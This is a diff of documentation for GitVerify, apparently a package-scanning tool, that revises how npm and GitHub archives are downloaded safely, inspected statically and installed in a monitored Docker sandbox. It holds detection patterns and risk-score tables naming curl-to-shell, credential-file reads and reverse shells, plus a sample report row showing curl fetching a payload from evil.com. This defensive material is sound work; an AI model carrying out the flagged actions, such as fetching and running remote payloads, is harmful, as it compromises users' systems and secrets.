@@ -1,46 +1,92 @@
 # GitVerify Sandbox Execution
 
 Layer 4 provides deep package analysis through two tiers:
-- **Tier 1**: Tarball analysis (always available, no setup)
+- **Tier 1**: Archive analysis (always available, no setup)
 - **Tier 2**: Docker sandbox (auto-enabled if Docker installed)
 
 ---
 
-## Tier 1: Tarball Analysis (Default)
+## Platform-Specific Paths
+
+Before running any commands, detect the platform and use appropriate paths:
+
+| Platform | Temp Directory | Example |
+|----------|---------------|---------|
+| Windows | `%TEMP%\gitverify\` (cmd) or `$env:TEMP\gitverify\` (PowerShell) | `C:\Users\you\AppData\Local\Temp\gitverify\` |
+| macOS/Linux | `/tmp/gitverify/` | `/tmp/gitverify/` |
+
+**Platform detection:**
+```bash
+# In bash/shell:
+if [[ "$OSTYPE" == "msys" || "$OSTYPE" == "cygwin" || "$OSTYPE" == "win32" ]]; then
+    GITVERIFY_TMP="$TEMP/gitverify"
+else
+    GITVERIFY_TMP="/tmp/gitverify"
+fi
+mkdir -p "$GITVERIFY_TMP"/{archive,extracted,results}
+```
+
+**Windows command equivalents:**
+| Unix Command | Windows (PowerShell) Equivalent |
+|-------------|-------------------------------|
+| `find /path -type f` | `Get-ChildItem -Path /path -Recurse -File` |
+| `tar -xzf file.tgz -C /dest` | `tar -xzf file.tgz -C /dest` (works in modern Windows) |
+| `xargs -r docker rm -f` | `ForEach-Object { docker rm -f $_ }` |
+| `grep pattern file` | `Select-String -Pattern "pattern" -Path file` |
+| `curl -sL url -o file` | `Invoke-WebRequest -Uri url -OutFile file` or `curl.exe -sL url -o file` |
+
+Throughout this document, paths use `$GITVERIFY_TMP` as a placeholder. Substitute the platform-appropriate path.
+
+---
+
+## Tier 1: Archive Analysis (Default)
 
 Works on any system, no setup required. Downloads and analyzes packages WITHOUT executing them.
 
 ### Workflow
 
-#### Step 1: Download Package Tarball
+#### Step 1: Download Package Archive
 
-For GitHub repos with package.json:
+**SECURITY CRITICAL:** Do NOT use `git clone` or `npm pack` for downloading:
+- `git clone` can trigger `post-checkout` hooks, malicious `.gitattributes` filters, and submodule-based attacks (CVE-2024-32002)
+- `npm pack` on a local clone runs `prepack` and `prepare` lifecycle scripts, which can execute arbitrary code
+
+**Safe download methods:**
+
+For GitHub repos:
 ```bash
-# Clone to temp directory
-git clone --depth 1 https://github.com/owner/repo /tmp/gitverify-scan
-cd /tmp/gitverify-scan
-
-# Create tarball without running any scripts
-npm pack --pack-destination /tmp/gitverify-tarballs
+# Download archive via GitHub API (no git hooks, no npm scripts, no .git directory)
+curl -sL https://github.com/owner/repo/archive/refs/heads/main.tar.gz \
+  -o "$GITVERIFY_TMP/archive/repo.tar.gz"
 ```
 
-For npm packages directly:
+For npm packages:
 ```bash
-npm pack <package-name> --pack-destination /tmp/gitverify-tarballs
+# Get the pre-built tarball URL from npm registry, then download it
+# This downloads the published tarball directly -- no scripts are executed
+TARBALL_URL=$(npm view <package-name> dist.tarball)
+curl -sL "$TARBALL_URL" -o "$GITVERIFY_TMP/archive/package.tgz"
 ```
 
-**This is safe** - `npm pack` only downloads, it does NOT execute any code.
+**Why these are safe:**
+- GitHub archive API returns a zip/tarball with NO `.git` directory (no hooks possible)
+- npm registry tarballs are pre-built artifacts -- downloading them does not execute any scripts
+- `curl` only downloads bytes to disk, it executes nothing
 
 #### Step 2: Extract and Inventory
 
 ```bash
-mkdir -p /tmp/gitverify-extracted
-tar -xzf /tmp/gitverify-tarballs/*.tgz -C /tmp/gitverify-extracted
+mkdir -p "$GITVERIFY_TMP/extracted"
+tar -xzf "$GITVERIFY_TMP/archive/"*.tgz -C "$GITVERIFY_TMP/extracted"
 ```
 
 List all files:
 ```bash
-find /tmp/gitverify-extracted -type f
+# macOS/Linux:
+find "$GITVERIFY_TMP/extracted" -type f
+
+# Windows PowerShell:
+Get-ChildItem -Path "$env:TEMP\gitverify\extracted" -Recurse -File
 ```
 
 #### Step 3: Analyze package.json Scripts
@@ -53,7 +99,9 @@ Parse the `scripts` section from package.json:
     "preinstall": "...",
     "install": "...",
     "postinstall": "...",
-    "prepare": "..."
+    "prepare": "...",
+    "prepack": "...",
+    "postpack": "..."
   }
 }
 ```
@@ -100,6 +148,7 @@ Apply ANALYSIS.md patterns to ALL extracted files:
 - Shell scripts
 - Python files (if any)
 - Configuration files
+- GitHub Actions workflow files (.github/workflows/)
 
 Check for:
 - Obfuscated code (base64, hex encoding, _0x variables)
@@ -107,6 +156,7 @@ Check for:
 - Suspicious URLs
 - Data exfiltration patterns
 - Reverse shell signatures
+- Malicious .npmrc or .yarnrc (custom registry redirects)
 
 ---
 
@@ -122,7 +172,7 @@ docker --version 2>/dev/null
 if [ $? -eq 0 ]; then
     echo "Docker available - enabling sandbox execution"
 else
-    echo "Docker not found - using tarball analysis only"
+    echo "Docker not found - using archive analysis only"
 fi
 ```
 
@@ -144,7 +194,7 @@ Would you like to install Docker for enhanced scanning?
 
 **Options:**
 1. **"Yes, help me install Docker"** → Provide OS-specific instructions
-2. **"No, static analysis is enough"** → Continue with tarball results
+2. **"No, static analysis is enough"** → Continue with archive analysis results
 3. **"I already have Docker"** → Help troubleshoot
 
 ### Docker Installation Instructions
@@ -169,15 +219,20 @@ Would you like to install Docker for enhanced scanning?
 ```
 
 **Linux:**
-```bash
-# Quick install
-curl -fsSL https://get.docker.com | sh
-
-# Add your user to docker group
-sudo usermod -aG docker $USER
-
-# Log out and back in for changes to take effect
 ```
+Follow the official Docker installation guide for your distribution:
+https://docs.docker.com/engine/install/
+
+For Ubuntu/Debian: https://docs.docker.com/engine/install/ubuntu/
+For Fedora: https://docs.docker.com/engine/install/fedora/
+For CentOS: https://docs.docker.com/engine/install/centos/
+
+After installation, add your user to the docker group:
+  sudo usermod -aG docker $USER
+Then log out and back in for changes to take effect.
+```
+
+**NOTE:** Do NOT use `curl | sh` to install Docker. That pattern is exactly what GitVerify flags as a critical security risk (+5 points). Always use the official installer or package manager.
 
 ### Docker Sandbox Workflow
 
@@ -205,15 +260,15 @@ Container is:
 ```bash
 CONTAINER=gitverify-sandbox-xxx
 
-# Install monitoring tools
+# Install monitoring tools inside the container (these run INSIDE Docker, not on host)
 docker exec $CONTAINER bash -c '
 apt-get update -qq && apt-get install -y -qq tcpdump procps 2>/dev/null
 '
 
-# Start network capture
+# Start network capture inside the container
 docker exec -d $CONTAINER tcpdump -i any -w /tmp/network.pcap 2>/dev/null
 
-# Create process monitor script
+# Create process monitor script inside the container
 docker exec $CONTAINER bash -c 'cat > /tmp/monitor.sh << "EOF"
 while true; do
   ps aux >> /tmp/processes.log
@@ -222,17 +277,19 @@ done
 EOF
 chmod +x /tmp/monitor.sh'
 
-# Start process monitoring
+# Start process monitoring inside the container
 docker exec -d $CONTAINER /tmp/monitor.sh
 ```
+
+Note: All monitoring commands run INSIDE the Docker container, not on the host machine. The /tmp paths here refer to the container's filesystem, not the host's.
 
 #### Step 3: Copy and Install Package
 
 ```bash
-# Copy tarball to container
-docker cp /tmp/gitverify-tarballs/package.tgz $CONTAINER:/sandbox/
+# Copy the downloaded archive to the container
+docker cp "$GITVERIFY_TMP/archive/package.tgz" $CONTAINER:/sandbox/
 
-# Extract and install
+# Extract and install INSIDE the container (isolated from host)
 docker exec $CONTAINER bash -c '
 cd /sandbox
 tar -xzf package.tgz
@@ -248,10 +305,11 @@ npm install 2>&1 | tee /tmp/install.log
 docker exec $CONTAINER pkill tcpdump 2>/dev/null
 docker exec $CONTAINER pkill -f monitor.sh 2>/dev/null
 
-# Copy results out
-docker cp $CONTAINER:/tmp/network.pcap /tmp/gitverify-results/
-docker cp $CONTAINER:/tmp/processes.log /tmp/gitverify-results/
-docker cp $CONTAINER:/tmp/install.log /tmp/gitverify-results/
+# Copy results from container to host temp directory
+mkdir -p "$GITVERIFY_TMP/results"
+docker cp $CONTAINER:/tmp/network.pcap "$GITVERIFY_TMP/results/"
+docker cp $CONTAINER:/tmp/processes.log "$GITVERIFY_TMP/results/"
+docker cp $CONTAINER:/tmp/install.log "$GITVERIFY_TMP/results/"
 
 # Destroy container
 docker kill $CONTAINER 2>/dev/null
@@ -261,12 +319,15 @@ docker kill $CONTAINER 2>/dev/null
 
 **Network Analysis:**
 ```bash
-# Parse captured packets
-tcpdump -r /tmp/gitverify-results/network.pcap -n 2>/dev/null | \
+# macOS/Linux:
+tcpdump -r "$GITVERIFY_TMP/results/network.pcap" -n 2>/dev/null | \
   grep -E "IP .* > " | \
   awk '{print $5}' | \
   cut -d'.' -f1-4 | \
   sort -u
+
+# Windows: Use Wireshark GUI to open the .pcap file, or:
+# docker run --rm -v "$GITVERIFY_TMP/results:/data" nicolaka/netshoot tcpdump -r /data/network.pcap -n
 ```
 
 Flag connections to:
@@ -276,9 +337,12 @@ Flag connections to:
 
 **Process Analysis:**
 ```bash
-# Find spawned processes
-grep -v "node\|npm\|sh\|bash" /tmp/gitverify-results/processes.log | \
+# macOS/Linux:
+grep -v "node\|npm\|sh\|bash" "$GITVERIFY_TMP/results/processes.log" | \
   awk '{print $11}' | sort -u
+
+# Windows PowerShell:
+Select-String -Path "$env:TEMP\gitverify\results\processes.log" -NotMatch "node|npm|sh|bash"
 ```
 
 Flag processes like:
@@ -288,37 +352,42 @@ Flag processes like:
 
 **Install Log Analysis:**
 ```bash
-# Check for suspicious output
-grep -iE "curl|wget|chmod|sudo|password|token|secret" /tmp/gitverify-results/install.log
+# macOS/Linux:
+grep -iE "curl|wget|chmod|sudo|password|token|secret" "$GITVERIFY_TMP/results/install.log"
+
+# Windows PowerShell:
+Select-String -Pattern "curl|wget|chmod|sudo|password|token|secret" -Path "$env:TEMP\gitverify\results\install.log"
 ```
 
 ---
 
 ## Risk Scoring
 
+**Canonical scoring is defined in SKILL.md. These values MUST match the master table there.**
+
 ### Tarball Analysis Findings
 
 | Finding | Points | Severity |
 |---------|--------|----------|
 | curl/wget piped to shell | +5 | CRITICAL |
-| chmod +x on downloaded file | +4 | CRITICAL |
+| chmod +x on downloaded file | +4 | HIGH |
 | Reads credential files (.npmrc, .ssh) | +3 | HIGH |
 | Accesses process.env + network | +3 | HIGH |
 | Base64/hex encoded payload > 500 chars | +3 | HIGH |
 | eval() or Function() with variable | +3 | HIGH |
-| Obfuscated variable names (_0x) | +2 | MEDIUM |
-| External URL not in allowlist | +1 | LOW |
+| Obfuscated variable names (_0x) | +3 | HIGH |
+| External URL not in allowlist | +1 | MEDIUM |
 
 ### Docker Sandbox Findings
 
 | Finding | Points | Severity |
 |---------|--------|----------|
-| Connects to unknown external server | +4 | HIGH |
 | Reads ~/.npmrc or ~/.ssh | +5 | CRITICAL |
-| Writes to hidden file locations | +3 | HIGH |
-| Spawns curl/wget process | +4 | HIGH |
-| Spawns shell (bash -c, sh -c) | +3 | HIGH |
 | Downloads and executes code | +5 | CRITICAL |
+| Connects to unknown external server | +4 | HIGH |
+| Spawns curl/wget process | +4 | HIGH |
+| Writes to hidden file locations | +3 | HIGH |
+| Spawns shell (bash -c, sh -c) | +3 | HIGH |
 | Accesses /etc/passwd or similar | +3 | HIGH |
 | Unusual network traffic volume | +2 | MEDIUM |
 
@@ -347,7 +416,7 @@ codeload.github.com
 ```markdown
 ## Layer 4: Package Analysis
 
-### Method: Tarball Deep Scan
+### Method: Archive Deep Scan
 Docker not detected - using static analysis only.
 
 ### Package Contents
@@ -377,7 +446,7 @@ Based on static analysis: {CLEAN | SUSPICIOUS | DANGEROUS}
 
 ---
 
-💡 **Want deeper analysis?**
+Want deeper analysis?
 Install Docker to run this package in isolation and monitor real behavior.
 [Would you like help installing Docker?]
 ```
@@ -395,22 +464,22 @@ Install Docker to run this package in isolation and monitor real behavior.
 ### Network Activity
 | Destination | Port | Status |
 |-------------|------|--------|
-| registry.npmjs.org | 443 | ✓ Expected |
-| github.com | 443 | ✓ Expected |
-| suspicious-domain.com | 443 | ⚠️ UNEXPECTED |
+| registry.npmjs.org | 443 | Expected |
+| github.com | 443 | Expected |
+| suspicious-domain.com | 443 | UNEXPECTED |
 
 ### File System Activity
 | Action | Path | Status |
 |--------|------|--------|
-| READ | /sandbox/node_modules/* | ✓ Expected |
-| READ | /root/.npmrc | ⚠️ CREDENTIAL FILE |
-| WRITE | /tmp/.hidden-config | ⚠️ HIDDEN FILE |
+| READ | /sandbox/node_modules/* | Expected |
+| READ | /root/.npmrc | CREDENTIAL FILE |
+| WRITE | /tmp/.hidden-config | HIDDEN FILE |
 
 ### Process Activity
 | Process | Command | Status |
 |---------|---------|--------|
-| node | npm install | ✓ Expected |
-| curl | https://evil.com/payload | ⚠️ SUSPICIOUS |
+| node | npm install | Expected |
+| curl | https://evil.com/payload | SUSPICIOUS |
 
 ### Behavioral Verdict
 {CLEAN | SUSPICIOUS | MALICIOUS}
@@ -423,12 +492,18 @@ Install Docker to run this package in isolation and monitor real behavior.
 Always clean up after analysis:
 
 ```bash
-# Remove extracted files
-rm -rf /tmp/gitverify-scan
-rm -rf /tmp/gitverify-tarballs
-rm -rf /tmp/gitverify-extracted
-rm -rf /tmp/gitverify-results
+# macOS/Linux:
+rm -rf /tmp/gitverify
 
-# Kill any orphaned containers
-docker ps -a | grep gitverify-sandbox | awk '{print $1}' | xargs -r docker rm -f
+# Windows cmd:
+rmdir /s /q "%TEMP%\gitverify"
+
+# Windows PowerShell:
+Remove-Item -Recurse -Force "$env:TEMP\gitverify"
+
+# Kill any orphaned Docker containers (all platforms):
+docker ps -a --filter "name=gitverify-sandbox" -q | xargs -r docker rm -f 2>/dev/null
+
+# Windows PowerShell Docker cleanup:
+docker ps -a --filter "name=gitverify-sandbox" -q | ForEach-Object { docker rm -f $_ }
 ```
